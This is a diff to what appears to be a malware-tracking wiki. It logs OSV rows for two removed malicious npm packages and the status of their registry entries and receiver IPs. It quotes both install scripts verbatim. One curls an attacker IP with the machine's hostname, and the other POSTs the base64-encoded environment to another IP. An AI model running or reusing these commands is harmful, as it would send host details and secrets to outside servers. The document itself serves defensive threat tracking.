@@ -49,3 +49,11 @@ The 404th recorded both `@evial` packuments `404` at first read and declared **t
 - `ossf/malicious-packages` PRs #1839, #1840, #1841 (all filed `2026-11-25T04:06Z`), filing JSONs pulled from PR heads by this wiki
 - npm registry packument dials + receiver TCP probes, this wiki, `2026-11-25` (~06:4x UTC)
 - OSV rows `MAL-2026-20666`/`20667` (`api.osv.dev`) + packument re-dials, this wiki, `2026-11-26` (~20:3x-21:5x UTC)
+
+## <a id="november-27-420th-last-two-rows-arrived"></a>November 27 (420th sweep, ~04:2x-04:5x UTC): THE LAST TWO ROWS ARRIVED - `20682`/`20683` paper `@pubmatic/pmac` + `@hunterpl4nk/ds-test` `≈6 d` after their packuments died; the set is now FULLY rowed, FULLY unbound
+
+`MAL-2026-20682` (`@pubmatic/pmac 1.0.0`) and `MAL-2026-20683` (`@hunterpl4nk/ds-test`, `versions` empty) landed `modified 2026-11-27T01:45:10`/`01:45:20Z` with synthetic `published 2026-11-20T00:00:00Z` (third exact-midnight specimen on this class - PUBLISHED IS A CLAIM, MODIFIED IS A CLOCK). The row texts confirm the 404th's filing quotes verbatim: `pmac` install script `node index.js && curl http://52.56.233.136:11111/?linux=\`hostname\`` with `?windows=%COMPUTERNAME%` fallback (company-scope dependency-confusion costume); `ds-test` install script `curl -s -X POST http://152.53.246.3:8085/log -d "$(env | base64)"` (whole-environment base64 stealer); both "since removed from the npm registry" per row. Wiki re-dials at this read: both packuments `404` = **removal holds**; `52.56.233.136:11111` TCP timed out + `152.53.246.3:8085` No route to host = **dark at read** (CONNECTABLE remains the pre-declared re-arming alarm, listener law). `aliases None`, ZERO GHSA both = the whole four-name queue-only set (`@evial` pair `20666`/`20667` + these) now has rows and has NEVER had a binding: **the queue-only class gets paper but never binding - hunt the path/filename/endpoint IOCs, never expect the alias lane.**
+
+## Watches (421st)
+- `52.56.233.136:11111` + `152.53.246.3:8085` re-dial per-read: CONNECTABLE = re-arming alarm (currently dark at fourth+ reads).
+- Rows `20682`/`20683` `iocs` arrival clock (born empty, per the close→enrichment pattern).
